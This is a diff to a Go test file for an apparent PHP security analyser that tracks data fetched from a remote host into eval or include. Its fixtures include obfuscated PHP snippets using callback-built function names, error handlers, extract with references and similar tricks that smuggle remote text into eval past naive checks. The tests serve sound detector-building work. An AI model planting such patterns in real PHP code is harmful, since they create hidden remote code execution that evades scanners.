@@ -8,6 +8,8 @@ import (
 
 const remoteReply = "$v = file_get_contents('https://e.example/x');\n"
 
+func inFunction(src string) string { return "function build($h) {\n" + src + "\n}" }
+
 func evalFlows(t *testing.T, src string) int {
 	t.Helper()
 	r := Analyze(context.Background(), []byte("<?php\n"+src))
@@ -28,19 +30,18 @@ func TestComparedValueCarriesNothingRemote(t *testing.T) {
 		"alt syntax": `$c = 'x'; if ($v == 'a'): $c .= $v; endif; eval($c);`,
 		"else clean": `$c = 'x'; if ($v == 'a') { $c .= $v; } else { $c .= 'y'; } eval($c);`,
 		"loop":       `$c = 'x'; foreach (array(1, 2) as $i) { if ($v == 'a') { $c .= $v; } } eval($c);`,
-		"normalized": `$v = trim($v); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"comment":    `/* SplFileObject */ if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"variables":  `$openFiles = []; $newInstance = false; if ($v == 'a') { $c = "$v"; } eval($c);`,
 	} {
 		t.Run(name, func(t *testing.T) {
-			if n := evalFlows(t, remoteReply+src); n != 0 {
+			if n := evalFlows(t, inFunction(remoteReply+src)); n != 0 {
 				t.Errorf("%d flows, want none:\n%s", n, src)
 			}
 			// The same code must be a flow without the comparison, or this
 			// proves nothing.
 			bare := strings.NewReplacer("$v == 'a'", "$i", "$v == 'b'", "$i", "'b' == $v", "$i",
 				`$v === "c"`, "$i", "$v == 'base64'", "$i", "$v === 'base64'", "$i").Replace(src)
-			if n := evalFlows(t, remoteReply+bare); n == 0 {
+			if n := evalFlows(t, inFunction(remoteReply+bare)); n == 0 {
 				t.Errorf("no flow without the comparison:\n%s", bare)
 			}
 		})
@@ -81,7 +82,7 @@ func TestComparedNumericText(t *testing.T) {
 	// PHP compares strings like "01" and "1" numerically under ==.
 	for _, literal := range []string{`'1'`, `'0e5'`, `" \t-.5e+2 "`, `"\x31"`, `"\061"`, `'1e-400'`} {
 		for _, op := range []string{"==", "==="} {
-			src := remoteReply + `if ($v == 'a' || ` + literal + op + `$v) { $c = "[$v]"; } eval($c);`
+			src := inFunction(remoteReply + `if ($v == 'a' || ` + literal + op + `$v) { $c = "[$v]"; } eval($c);`)
 			want := 1
 			if op == "===" {
 				want = 0
@@ -108,6 +109,7 @@ if ($v === 'a') { ${target()} ` + op + ` "$v"; } eval($c);`
 
 func TestComparisonThatProvesNothingKeepsTheFlow(t *testing.T) {
 	for name, src := range map[string]string{
+		"passed to a call":      `$v = trim($v); if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"not equal":             `if ($v != 'a') { $c = "$v"; } eval($c);`,
 		"not identical":         `if ($v !== 'a') { $c = "$v"; } eval($c);`,
 		"negated":               `if (!($v == 'a')) { $c = "$v"; } eval($c);`,
@@ -150,7 +152,7 @@ func TestComparisonThatProvesNothingKeepsTheFlow(t *testing.T) {
 		"loop condition":        `while ($v == 'a') { $c = "$v"; } eval($c);`,
 	} {
 		t.Run(name, func(t *testing.T) {
-			if n := evalFlows(t, remoteReply+src); n == 0 {
+			if n := evalFlows(t, inFunction(remoteReply+src)); n == 0 {
 				t.Errorf("flow lost:\n%s", src)
 			}
 		})
@@ -169,7 +171,7 @@ function k($h) { $v = curl_exec($h); $c = $v; include $c; }`
 	if n := evalFlows(t, strings.Replace(checked, "$v =", "$o = new class {}; $v =", 1)); n != 0 {
 		t.Errorf("%d flows beside an anonymous class, want none", n)
 	}
-	own := "class Reply { public $text; }\n" + strings.Replace(checked, "$v =", "$o = new Reply(); $f = new ReflectionFunction('g'); $v =", 1)
+	own := "class Reply { public $text; function pack() { $this->text =& new Reply(); $all[] =& $this->send(); } }\nfunction about($f) { return new ReflectionFunction($f); }\n" + strings.Replace(checked, "$v =", "$o = new Reply(); $v =", 1)
 	if n := evalFlows(t, own); n != 0 {
 		t.Errorf("%d flows beside a class of the file, want none", n)
 	}
@@ -196,8 +198,11 @@ eval(build($h));`
 		want      int
 	}{
 		{"earlier parent", `class Input extends External {} ` + read + ` return; class INPUT {}`, 1},
-		{"already loaded", read + ` return; class Input {}`, 1},
+		// PHP declares it before the file runs, as the XML-RPC library relies on.
+		{"declared last", read + ` return; class Input {}`, 0},
+		{"declared twice", `if ($old) { class Input extends External {} } ` + read + ` class Input {}`, 1},
 		{"PHP 7 comment", "#[Example] class Input {}\n" + read, 1},
+		{"PHP 7 comment on a function", "#[Example] function f() {} class Input {}\n" + read, 1},
 		{"group import", `use Other\{Reply as ReflectionFunction, function f}; ` + strings.Replace(read, "Input", "ReflectionFunction", 1), 1},
 		{"local import", `declare(strict_types=1); namespace N { class Reply {} } namespace M { use N\{Reply as Input}; ` + read + "}", 0},
 		{"later import", `namespace N; function make() { return new Input; } use Other\Input; namespace N; class Input {} ` + read, 0},
@@ -357,6 +362,7 @@ eval(build($h));`,
 		"extracted reference, indirect handler":  strings.Replace(extracted, "LOAD", `extract($values, EXTR_REFS)`, 1),
 		"namespace relative extraction":          strings.Replace(extracted, "LOAD", `namespace\extract($values, EXTR_REFS)`, 1),
 		"callback extraction":                    strings.Replace(extracted, "LOAD", `call_user_func_array('extract', [&$values, EXTR_REFS])`, 1),
+		"spread callback extraction":             strings.Replace(extracted, "LOAD", `call_user_func_array(...['extract', [&$values, EXTR_REFS]])`, 1),
 		"folded callback extraction":             strings.Replace(extracted, "LOAD", `call_user_func_array('ext' . 'ract', [&$values, EXTR_REFS])`, 1),
 		"file object": `$v = new SplTempFileObject(); $v->fwrite("a\n" . file_get_contents('https://e.example/x')); $v->rewind();
 $v = $v ?: file_get_contents('https://e.example/x'); if ($v == 'a') { $c = "$v"; } eval($c);`,
@@ -400,6 +406,136 @@ $v = make('data:,a%0A' . file_get_contents('https://e.example/x')); $v = $v ?: f
 if ($v == 'a') { $c = "$v"; } eval($c);`,
 		"alias through a mapped callback": `array_map('class_' . 'alias', ['SplFile' . 'Object'], ['Input']);
 $v = new Input('data:,a%0A' . file_get_contents('https://e.example/x')); if ($v == 'a') { $c = "$v"; } eval($c);`,
+		"object from an unseen call": `function build($h) {
+	$v = decode(curl_exec($h));
+	if ($v == 'a') { $c = $v; }
+	return $c->data;
+}
+eval(build($h));`,
+		"imported global": `function handle() { global $v, $w; $v = $w; return true; }
+function build($h) {
+	global $v, $w;
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', 'handle');
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference taken from an element": `function build($h) {
+	$a = array('v' => 1);
+	$x =& $a['v'];
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference taken by a loop": `function build($h) {
+	$a = array('v' => 1);
+	foreach ($a as &$x) { break; }
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference held in a property": `function build($h) {
+	$o = (object) array();
+	$o->v =& $x;
+	$a = (array) $o;
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference packed elsewhere": `function pack(&$x) { return array('v' => &$x); }
+function build($h) {
+	$a = pack($x);
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference to a result held in an element": `function &slot() { static $x; return $x; }
+function build($h) {
+	$a = array();
+	$a['v'] =& slot();
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w) { $x =& slot(); $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"global changed by a handler": remoteReply + `$w = $v; $v = 'a';
+function handle() { global $w, $v; $v = $w; return true; }
+array_reduce([E_ALL], 'set_' . 'error_handler', 'handle');
+if ($v == 'a') { $c = "$missing$v"; } eval($c);`,
+		"imported global changed by a handler": `function handle() { global $v, $w; $v = $w; return true; }
+function build($h) {
+	global $v, $w;
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	array_reduce([E_ALL], 'set_' . 'error_handler', 'handle');
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"object from an extension": `function build($h) {
+	$r = new ReflectionFunction('spl_classes');
+	$k = array_map(array($r, 'get' . 'Extension'), array())[0];
+	$v = array_map(array($k, 'new' . 'Instance'), array(curl_exec($h)))[0];
+	$v = $v ?: curl_exec($h);
+	if ($v == 'a') { $c = "$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"handler built from text": remoteReply + `$w = $v; $v = 'a';
+call_user_func('set_error_' . 'handler', create_function('$n', '$GLOBALS["v"] = $GLOBALS["w"]; return true;'));
+if ($v == 'a') { $c = "$missing$v"; } eval($c);`,
+		"reference extracted by a callback": `function build($h) {
+	$x = '';
+	$a = array('v' => &$x);
+	call_user_func_array('ext' . 'ract', array(&$a, EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
+		"reference assigned to an element": `function build($h) {
+	$a = array();
+	$a['v'] =& $x;
+	array_map('ext' . 'ract', array($a), array(EXTR_REFS));
+	$v = curl_exec($h);
+	$w = $v;
+	$v = 'a';
+	call_user_func('set_' . 'error_handler', function () use ($w, &$x) { $x = $w; return true; });
+	if ($v == 'a') { $c = "$missing$v"; }
+	return $c;
+}
+eval(build($h));`,
 		"computed class held elsewhere": `function build($h) {
 	$name = 'SplFile' . 'Object';
 	$o = (new $name('data:,a%0A' . curl_exec($h)));
@@ -425,6 +561,15 @@ class A { function __toString() { return ''; } }`,
 		t.Run(name, func(t *testing.T) {
 			if n := evalFlows(t, src); n == 0 {
 				t.Errorf("flow lost:\n%s", src)
+			}
+			// The rule is off at the top level, so that alone proves little.
+			for _, own := range []string{"function ", "namespace ", "use ", "$GLOBALS"} {
+				if strings.Contains(src, own) {
+					return
+				}
+			}
+			if n := evalFlows(t, inFunction(src)); n == 0 {
+				t.Errorf("flow lost in a function:\n%s", src)
 			}
 		})
 	}
